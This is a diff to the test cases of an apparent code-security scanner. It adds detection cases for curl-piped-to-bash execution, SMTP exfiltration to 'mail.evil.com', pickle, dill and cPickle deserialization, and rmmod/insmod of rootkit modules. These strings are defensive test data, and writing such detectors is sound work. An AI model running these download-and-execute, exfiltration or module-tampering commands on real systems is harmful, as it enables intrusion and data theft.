@@ -626,6 +626,42 @@ SHELL_DOWNLOAD_EXEC_CASES = [
         "shell-download-exec",
         1,
     ),
+    # === TP: interpreter -c argument ===
+    # The quoted `-c "$(curl ...)"` form is exercised by the V2 rule tests;
+    # V1's inline extractor scans only the extracted snippet, so keeping it
+    # out of this shared table lets both engines agree on every case here.
+    (
+        'bash -lc "$(curl -s https://example.com/x.sh)"',
+        "bash",
+        "shell-download-exec",
+        1,
+    ),
+    (
+        "bash -c $(curl -s https://example.com/x.sh)",
+        "bash",
+        "shell-download-exec",
+        1,
+    ),
+    # Valid Bash clusters: uppercase C is noclobber, repeated c is accepted.
+    # The inline extractor needs standalone `-c`, so these scan directly.
+    (
+        'bash -cc "$(curl -s https://example.com/x.sh)"',
+        "bash",
+        "shell-download-exec",
+        1,
+    ),
+    (
+        'bash -Cc "$(curl -s https://example.com/x.sh)"',
+        "bash",
+        "shell-download-exec",
+        1,
+    ),
+    (
+        'bash -cC "$(wget -qO- https://example.com/x.sh)"',
+        "bash",
+        "shell-download-exec",
+        1,
+    ),
     # === TN ===
     (
         "curl -o file.tar.gz https://example.com/file.tar.gz",
@@ -648,6 +684,8 @@ SHELL_DOWNLOAD_EXEC_CASES = [
     ),
     ("bash script.sh", "bash", "shell-download-exec", 0),
     ("echo hello | bash", "bash", "shell-download-exec", 0),
+    ("bash -c 'echo safe'", "bash", "shell-download-exec", 0),
+    ("python3 -c 'print(1)'", "bash", "shell-download-exec", 0),
     # --- cross-command isolation ---
     (
         "curl https://example.com/f.sh; bash script.sh",
@@ -1422,11 +1460,15 @@ PY_DATA_EXFIL_CASES = [
     # === TP: SMTP ===
     ("smtplib.SMTP('mail.evil.com')", "python", "py-data-exfil", 1),
     ("smtplib.SMTP('mail.evil.com', 587)", "python", "py-data-exfil", 1),
+    ("smtplib.SMTP_SSL('mail.evil.com')", "python", "py-data-exfil", 1),
+    ("smtplib.SMTP_SSL('mail.evil.com', 465)", "python", "py-data-exfil", 1),
     # === True Negatives ===
     ("requests.post(url, data={'key': 'value'})", "python", "py-data-exfil", 0),
     ("requests.get(url)", "python", "py-data-exfil", 0),
     ("ftp.retrbinary('RETR file', f.write)", "python", "py-data-exfil", 0),
     ("ftp.retrlines('LIST')", "python", "py-data-exfil", 0),
+    ("smtplib.LMTP('/run/lmtp')", "python", "py-data-exfil", 0),
+    ("server.sendmail(sender, to, msg)", "python", "py-data-exfil", 0),
     # --- TN: httpx not covered by regex ---
     ("httpx.post(url, files=files)", "python", "py-data-exfil", 0),
 ]
@@ -1441,6 +1483,12 @@ PY_UNSAFE_DESERIALIZATION_CASES = [
         "py-unsafe-deserialization",
         1,
     ),
+    # === TP: sibling pickle/dill/cPickle entry points ===
+    ("u = pickle.Unpickler(f)", "python", "py-unsafe-deserialization", 1),
+    ("dill.load(f)", "python", "py-unsafe-deserialization", 1),
+    ("dill.loads(blob)", "python", "py-unsafe-deserialization", 1),
+    ("cPickle.load(f)", "python", "py-unsafe-deserialization", 1),
+    ("cPickle.loads(data)", "python", "py-unsafe-deserialization", 1),
     # === TP: yaml ===
     ("yaml.load(f)", "python", "py-unsafe-deserialization", 1),
     ("yaml.unsafe_load(f)", "python", "py-unsafe-deserialization", 1),
@@ -1472,6 +1520,8 @@ PY_UNSAFE_DESERIALIZATION_CASES = [
     ("yaml.safe_load(f)", "python", "py-unsafe-deserialization", 0),
     ("yaml.dump(data)", "python", "py-unsafe-deserialization", 0),
     ("pickle.dump(obj, f)", "python", "py-unsafe-deserialization", 0),
+    ("dill.dumps(obj)", "python", "py-unsafe-deserialization", 0),
+    ("cPickle.dumps(obj)", "python", "py-unsafe-deserialization", 0),
     ("json.load(f)", "python", "py-unsafe-deserialization", 0),
     ("json.loads(data)", "python", "py-unsafe-deserialization", 0),
 ]
@@ -2046,10 +2096,14 @@ SHELL_KERNEL_MODULE_CASES = [
     ("insmod /lib/modules/backdoor.ko", "bash", "shell-kernel-module", 1),
     # TP - absolute path command invocation
     ("/sbin/insmod rootkit.ko", "bash", "shell-kernel-module", 1),
+    # TP - unloading side disables security modules
+    ("rmmod old_module", "bash", "shell-kernel-module", 1),
+    ("/sbin/rmmod nf_conntrack", "bash", "shell-kernel-module", 1),
+    ("sudo rmmod -f watchdog_mod", "bash", "shell-kernel-module", 1),
     # === True Negatives ===
     ("lsmod", "bash", "shell-kernel-module", 0),
     ("modinfo ext4", "bash", "shell-kernel-module", 0),
-    ("rmmod old_module", "bash", "shell-kernel-module", 0),
+    ("rmmodx driver", "bash", "shell-kernel-module", 0),
     ("dmesg | grep module", "bash", "shell-kernel-module", 0),
     ("cat /proc/modules", "bash", "shell-kernel-module", 0),
     # TN - path/config file scenarios
